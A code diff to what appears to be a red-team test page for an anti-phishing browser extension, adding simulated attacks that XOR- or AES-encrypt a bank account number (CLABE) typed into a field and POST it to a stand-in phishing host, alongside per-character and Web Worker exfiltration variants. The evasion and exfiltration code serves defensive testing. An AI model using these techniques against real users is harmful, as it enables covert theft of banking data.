@@ -77,10 +77,26 @@
         document.body.dispatchEvent(new KeyboardEvent('keydown', { key: 'Enter', bubbles: true }));
         document.elementFromPoint(innerWidth / 2, innerHeight / 2)?.click();
       } },
-    { id: 'xor', level: 'v2', name: 'Cifrado XOR', desc: 'El kit cifra antes de enviar. Sin la llave no hay forma de reconocerlo. Limitación declarada.',
+    { id: 'xor', level: 'v2', name: 'Cifrado XOR', desc: 'El kit cifra antes de enviar y el dato solo existe como variable de JavaScript, no en un campo. Sin contexto no hay forma de reconocerlo. Limitación declarada.',
       run: (t) => { const k = 0x5a; const enc = btoa(String.fromCharCode(...[...CLABE].map((c) => c.charCodeAt(0) ^ k))); return fetch(`${PHISH}/api/x`, { method: 'POST', body: JSON.stringify({ p: enc, token: t }) }).catch(() => {}); } },
     { id: 'teclazo', level: 'extra', minHits: CLABE.length, name: 'Un carácter por petición', desc: 'Manda cada dígito por separado. Ninguna petición lleva el dato completo; se reconoce el patrón por destino y se corta el flujo.',
       run: async (t) => { for (const [i, c] of [...CLABE].entries()) await fetch(`${PHISH}/k?i=${i}&c=${c}&token=${t}`).catch(() => {}); } },
+    // ── Cifrado con el dato escrito en un campo (lo realista: la persona lo tecleó). El hook no lo lee, pero ve el contexto. ──
+    { id: 'xor-campo', level: 'nivel 2', name: 'XOR sobre un campo escrito', desc: 'La CLABE está escrita en un campo y el kit la cifra con XOR antes de enviarla. No se puede leer, pero la página tiene un dato sensible y el bloque opaco va a una imitación: se detiene.',
+      run: (t) => {
+        const inp = document.createElement('input'); inp.name = 'clabe'; inp.value = CLABE; stage.appendChild(inp);
+        const enc = btoa(String.fromCharCode(...[...inp.value].map((c) => c.charCodeAt(0) ^ 0x5a)));
+        return fetch(`${PHISH}/api/xc`, { method: 'POST', body: JSON.stringify({ p: enc, token: t }) }).catch(() => {});
+      } },
+    { id: 'aes-webcrypto', level: 'nivel 2', name: 'AES-GCM (WebCrypto) sobre un campo', desc: 'Igual, con cifrado de verdad: AES-GCM con una llave que solo conoce la página. Irreversible; se detiene por contexto.',
+      run: async (t) => {
+        const inp = document.createElement('input'); inp.name = 'clabe'; inp.value = CLABE; stage.appendChild(inp);
+        const key = await crypto.subtle.generateKey({ name: 'AES-GCM', length: 128 }, true, ['encrypt']);
+        const iv = crypto.getRandomValues(new Uint8Array(12));
+        const ct = new Uint8Array(await crypto.subtle.encrypt({ name: 'AES-GCM', iv }, key, new TextEncoder().encode(inp.value)));
+        const all = new Uint8Array(iv.length + ct.length); all.set(iv); all.set(ct, iv.length);
+        return fetch(`${PHISH}/api/aes`, { method: 'POST', body: JSON.stringify({ p: btoa(String.fromCharCode(...all)), token: t }) }).catch(() => {});
+      } },
     // ── Puertas que el hook de la página NO ve: solo la red de seguridad (webRequest) las alcanza. ──
     // Honestidad: la 1.ª petición YA salió (en MV3 webRequest solo observa). Lo que se mide es que el resto se corta.
     { id: 'worker', level: 'red', sends: 6, name: 'fetch desde un Worker', desc: 'El fetch lo hace un Web Worker, donde ningún script de la extensión corre. La 1.ª petición sale; la red de seguridad corta el resto y avisa.',
@@ -156,6 +172,7 @@
   async function attack(a) {
     const t = tok();
     setRes(a, 'wait', 'atacando…');
+    stage.textContent = ''; // sin restos de ataques anteriores: un formulario viejo con la CLABE le daría contexto de más a un cifrado
     state.set(a.id, { token: t });
     sessionStorage.setItem('rt-last', JSON.stringify({ id: a.id, token: t }));
     try { await a.run(t); } catch (e) { /* un ataque que truena no cuenta como evasión */ }
